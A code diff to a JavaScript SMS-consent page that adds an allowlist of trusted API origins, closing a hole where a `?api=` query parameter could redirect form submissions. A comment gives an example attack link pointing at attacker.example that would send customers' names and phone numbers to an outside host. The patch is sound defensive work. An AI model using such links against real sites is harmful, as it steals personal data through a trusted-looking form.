@@ -2,6 +2,18 @@ import { sanitizeString } from "./utils/sanitize.js";
 
 const CONSENT_STORAGE_KEY = "tradeflow.smsConsentRecords";
 
+// Origins this page is allowed to send the customer's name/mobile/consent to
+// via the `?api=` override. Without this allowlist, a link like
+// `https://www.tradeflow-llc.com/sms-consent?api=https://attacker.example/x`
+// rendered the genuine, correctly-branded consent form on the genuine domain
+// and posted the customer's PII to the attacker -- a link-only attack (no
+// XSS needed) that could be pasted straight into a text message.
+const DEFAULT_API_PATH = "/api/sms-consents";
+const TRUSTED_API_ORIGINS = new Set([
+  new URL(window.location.href).origin,
+  "https://api.tradeflow-llc.com"
+]);
+
 const elements = {
   consentCheckbox: document.getElementById("consentCheckbox"),
   consentForm: document.getElementById("consentForm"),
@@ -35,7 +47,7 @@ async function bootstrap() {
   const params = new URLSearchParams(window.location.search);
   const token = sanitizeString(params.get("token"));
   const rawApi = sanitizeString(params.get("api"));
-  state.apiUrl = resolveApiUrl(rawApi || "/api/sms-consents");
+  state.apiUrl = resolveApiUrl(rawApi || DEFAULT_API_PATH);
 
   try {
     if (token) {
@@ -297,6 +309,11 @@ async function fetchJson(url, { method = "GET", body = undefined } = {}) {
 function resolveApiUrl(rawApi) {
   const apiUrl = new URL(rawApi, window.location.href);
   apiUrl.hash = "";
+
+  if (!TRUSTED_API_ORIGINS.has(apiUrl.origin)) {
+    return new URL(DEFAULT_API_PATH, window.location.href);
+  }
+
   return apiUrl;
 }
 
